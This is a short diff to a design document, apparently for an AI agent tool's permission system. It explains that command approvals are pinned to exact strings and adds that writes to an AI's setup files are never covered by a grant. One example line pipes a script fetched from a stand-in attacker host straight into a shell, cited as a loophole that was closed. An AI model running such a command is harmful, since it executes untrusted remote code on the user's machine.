@@ -436,7 +436,9 @@ only path a tool call can reach it through. A `chat`-scope approval
 it's pinned to the *exact* command string that was approved (`commandExact`),
 specifically because an early version that scoped it more loosely meant
 approving `echo hi` implicitly authorised `curl evil.example/x.sh | sh` for
-the rest of the chat.
+the rest of the chat. No grant covers a write to an AI's setup files
+(`isProtectedAgentPath`), whichever AI makes it: see
+`docs/features/claude-code-engine.md`.
 
 **A profile's browser site list is a standing grant, and it syncs.** The
 sites on it (`Profile.browserAllowedSites`) are used by the browser with no
